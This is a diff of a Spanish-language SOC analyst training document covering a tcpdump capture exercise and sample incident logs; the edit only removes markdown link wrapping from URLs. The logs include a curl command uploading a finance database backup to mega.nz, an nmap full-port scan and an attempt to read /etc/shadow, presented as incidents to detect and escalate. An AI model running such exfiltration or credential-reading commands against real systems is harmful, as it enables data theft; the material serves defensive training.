@@ -87,7 +87,7 @@ Captura y análisis de tráfico HTTP con `tcpdump` para trazar una petición web
 sudo tcpdump -i eth0 -w captura_modulo2.pcap 'tcp port 80'
 
 # 2. Generación de petición con User-Agent personalizado (segunda pestaña)
-curl -A "Nikto-Test-SOC" [http://httpbin.org/get](http://httpbin.org/get)
+curl -A "Nikto-Test-SOC" http://httpbin.org/get
 
 # 3. Lectura y validación del .pcap
 tcpdump -nn -r captura_modulo2.pcap
@@ -190,7 +190,7 @@ Usuario `invitado_01` sin privilegios intentó leer `/etc/shadow` vía `sudo cat
 Actividad fuera de horario: `admin_maint` ejecuta escaneo `nmap` completo y exfiltra `db_finance.zip` hacia `mega.nz` con `curl`.
 ```text
 2026-10-18T03:30:12Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=nmap -sS -p 1-65535 192.168.1.0/24
-2026-10-18T03:32:45Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=curl -F "file=@/var/backups/db_finance.zip" [https://mega.nz/upload](https://mega.nz/upload)
+2026-10-18T03:32:45Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=curl -F "file=@/var/backups/db_finance.zip" https://mega.nz/upload
 ```
 * **Acción L1 → L2:** Aislamiento de red de `SOC-FINANCE-01` para cortar la exfiltración y escalamiento inmediato a L2/IR por exfiltración confirmada y posible movimiento lateral.
 
